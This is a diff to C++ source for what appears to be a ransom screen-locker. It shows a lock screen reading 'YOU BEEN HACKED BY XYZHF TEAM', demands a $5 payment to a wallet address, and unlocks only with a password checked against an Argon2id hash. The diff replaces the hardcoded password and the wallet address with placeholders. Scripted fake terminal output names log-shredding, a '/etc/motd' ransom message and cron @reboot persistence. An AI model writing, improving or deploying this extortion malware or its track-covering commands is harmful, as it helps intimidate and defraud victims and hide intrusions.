@@ -22,7 +22,7 @@
 #include <sys/stat.h>
 #include <dirent.h>
 
-static const char* kProvisionPassword = "5$wiN";
+static const char* kEmbeddedHash = "PLACEHOLDER_HASH";
 static const char* kHashFileName      = "hash.phc";
 static const uint32_t kT = 3, kM = 65536, kP = 4, kSaltLen = 16, kHashLen = 32;
 
@@ -131,12 +131,12 @@ static std::string make_phc(const std::string& pwd) {
     return enc;
 }
 static std::string load_or_provision_hash() {
+    if (kEmbeddedHash && strncmp(kEmbeddedHash, "$argon2id$", 10) == 0) {
+        return kEmbeddedHash;
+    }
     std::string path = hash_path(), h;
     if (read_file(path, h)) return h;
-    std::string phc = make_phc(kProvisionPassword);
-    if (phc.empty()) return {};
-    write_file(path, phc + "\n");
-    return phc;
+    return {};
 }
 
 // ---------- fonts ----------
@@ -328,7 +328,7 @@ static void build_final_cache() {
     g_finalInputRect = F.input;
     const char* texts[3] = {
         "YOU BEEN HACKED BY XYZHF TEAM",
-        "SEND $5 ON 0xc1B15D88b623Cc40a21BC73f663b8c1b96f744E4",
+        "SEND $5 ON PLACEHOLDER_ADDRESS",
         "AND YOU GET PASSWORD"
     };
     float sizes[3] = { 22.0f*g_s, 20.0f*g_s, 22.0f*g_s };
@@ -552,7 +552,7 @@ int main(int argc, char** argv) {
         "root@node:~# echo '[!] files encrypted — 24h window' > /etc/motd",
         "root@node:~# shred -u /var/log/syslog /var/log/auth.log /var/log/wtmp",
         "[+] persistence: cron @reboot -> /tmp/.cache/kworker",
-        "[+] done. pay 0xc1B15D88...6f744E4 — 5 USD — get password",
+        "[+] done. pay PLACEHOLDER_ADDRESS_SHORT — 5 USD — get password",
     };
     g_termTotalChars = 0;
     for (size_t i = 0; i < g_termLines.size(); ++i) {
